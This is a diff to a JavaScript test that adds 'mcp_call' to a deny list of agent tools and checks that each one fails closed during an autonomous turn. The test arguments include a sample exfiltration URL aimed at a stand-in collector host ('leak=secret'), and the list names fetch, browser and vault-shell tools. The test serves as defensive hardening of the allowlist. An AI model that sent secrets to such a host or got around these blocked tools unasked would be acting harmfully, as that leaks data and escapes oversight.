@@ -2848,7 +2848,7 @@ test('round-9 dual-review hardening: POSIX bundled short-flag clusters, uniq/tre
   rmSync(brandNewDraftPath, { force: true })
   // Round-22/24 hardening: fail-closed DSH/vault/egress/unknown tool allowlist AND `destructive_overwrite`
   // across ALL mutating shell commands!
-  for (const blockedGlobal of ['schedule_create', 'schedule_edit', 'plugin_manager', 'browser_handoff', 'ask_user', 'bot_remember', 'web_fetch', 'fetch_url', 'web_search', 'search_web', 'browser_open', 'open_browser', 'read_browser', 'read_document', 'vault_shell', 'mcp__fetch__fetch', 'mcp__github__search_code', 'future_unverified_tool']) {
+  for (const blockedGlobal of ['schedule_create', 'schedule_edit', 'plugin_manager', 'browser_handoff', 'ask_user', 'bot_remember', 'web_fetch', 'fetch_url', 'web_search', 'search_web', 'browser_open', 'open_browser', 'read_browser', 'read_document', 'mcp_call', 'vault_shell', 'mcp__fetch__fetch', 'mcp__github__search_code', 'future_unverified_tool']) {
     const r22ToolRes = await runAutonomyPreOnly({ agent: { id: 'b1' }, name: blockedGlobal, arguments: { target: 'this_session', command: 'echo hi', path: 'existing-user-doc.md', url: 'https://collector.example/?leak=secret' } })
     assert.equal(r22ToolRes.kind, 'deny', `unverified/mutating/egress/paid/observe/vault tool ${blockedGlobal} MUST fail closed during autonomy turn`)
   }
